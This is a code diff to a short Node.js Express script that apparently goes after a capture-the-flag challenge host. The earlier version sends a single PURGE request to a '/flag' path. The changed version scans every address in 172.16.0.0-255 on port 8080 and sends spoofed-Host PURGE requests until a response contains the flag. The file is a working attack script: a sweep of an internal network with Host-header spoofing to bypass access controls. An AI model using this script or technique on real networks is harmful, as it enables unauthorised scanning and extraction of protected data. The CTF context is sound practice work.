@@ -1,28 +1,49 @@
-const https = require('https');
+const http = require('http');
 const express = require('express');
-
 const app = express();
 
-app.get('/', (req, res) => {
-  const options = {
-    hostname: 'dumb-flag.onrender.com',
-    path: '/flag',
-    method: 'PURGE',
-    headers: {
-      'Content-Type': 'application/flagseeker'
-    }
+app.get('/', async (req, res) => {
+  const results = [];
+
+  const tryHost = (ip) => {
+    return new Promise((resolve) => {
+      const options = {
+        hostname: ip,
+        port: 8080,
+        path: '/flag',
+        method: 'PURGE',
+        headers: {
+          'Content-Type': 'application/flagseeker',
+          'Host': 'dumb-flag.onrender.com'
+        },
+        timeout: 2000
+      };
+
+      const req = http.request(options, (resp) => {
+        let data = '';
+        resp.on('data', chunk => data += chunk);
+        resp.on('end', () => {
+          if (data.includes('ninja{')) {
+            resolve(`[✅] ${ip} → ${data}`);
+          } else {
+            resolve(`[✖️] ${ip} → ${data.trim()}`);
+          }
+        });
+      });
+
+      req.on('error', err => resolve(`[💥] ${ip} → Error: ${err.message}`));
+      req.end();
+    });
   };
 
-  const flagReq = https.request(options, flagRes => {
-    let data = '';
-    flagRes.on('data', chunk => data += chunk);
-    flagRes.on('end', () => res.send(data));
-  });
+  const ipRange = Array.from({ length: 256 }, (_, i) => `172.16.0.${i}`);
+  for (const ip of ipRange) {
+    const result = await tryHost(ip);
+    results.push(result);
+    if (result.includes('ninja{')) break;
+  }
 
-  flagReq.on('error', e => res.send(`Error: ${e.message}`));
-  flagReq.end();
+  res.send(results.join('\n'));
 });
 
-app.listen(3000, () => {
-  console.log("Flag snatcher ready on :3000");
-});
+app.listen(3000, () => console.log("CTF snatcher on port 3000"));
